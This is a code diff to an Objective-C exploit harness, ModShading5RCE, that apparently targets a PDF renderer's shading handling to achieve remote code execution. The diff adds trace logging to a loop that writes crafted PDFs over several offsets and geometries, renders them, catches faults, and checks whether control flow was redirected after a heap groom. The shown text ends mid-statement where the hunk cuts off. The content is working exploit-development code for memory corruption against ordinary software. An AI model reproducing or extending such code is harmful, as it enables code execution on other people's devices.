@@ -407,7 +407,17 @@ NSString *ModShading5RCE(void) {
 
     for (int li = 0; li < 3 && !corrupted; li++) {
         for (int gi = 0; gi < ng && !corrupted; gi++) {
-            if (write_pdf4(path, m, geo[gi].nout, geo[gi].vpr, geo[gi].rows) != 0) continue;
+            // Per-iteration trace: the loop is 3 offsets x 6 geometries = 18
+            // render_pdf calls, each of which can fault, and without a line per
+            // iteration the whole chain goes silent after the groom - there is
+            // no way to tell a slow render from a hung one.
+            AvePost([NSString stringWithFormat:@"112611 RCE: try len_off=%#llx geo=%d/%d "
+                      "(rows=%d vpr=%d nout=%d)", (unsigned long long)len_offs[li],
+                      gi + 1, ng, geo[gi].rows, geo[gi].vpr, geo[gi].nout]);
+            if (write_pdf4(path, m, geo[gi].nout, geo[gi].vpr, geo[gi].rows) != 0) {
+                AvePost(@"112611 RCE: write_pdf4 failed");
+                continue;
+            }
             g_rce_mode = 1;
             g_rce_target = d0_addr + len_offs[li];
             g_rce_redirected = 0; g_sig = 0; g_far = 0; g_pc = 0; g_esr = 0;
@@ -415,11 +425,16 @@ NSString *ModShading5RCE(void) {
                 g_in_probe = 1;
                 render_pdf(path);
                 g_in_probe = 0;
+                AvePost(@"112611 RCE: render returned (no fault)");
             } else {
                 g_in_probe = 0;
                 AvePost(@"112611 RCE: second fault after redirect (unmapped)");
             }
             g_rce_mode = 0;
+            AvePost([NSString stringWithFormat:@"112611 RCE: redirected=%d sig=%d far=%#llx "
+                      "pc=%#llx esr=%#llx", g_rce_redirected, g_sig,
+                      (unsigned long long)g_far, (unsigned long long)g_pc,
+                      (unsigned long long)g_esr]);
             if (!g_rce_redirected) continue;
             if (CFDataGetBytePtr(d0) != (const uint8_t *)d0_bytes) {
                 AvePost([NSString stringWithFormat:@"112611 RCE: +%#llx moved _bytes, not "
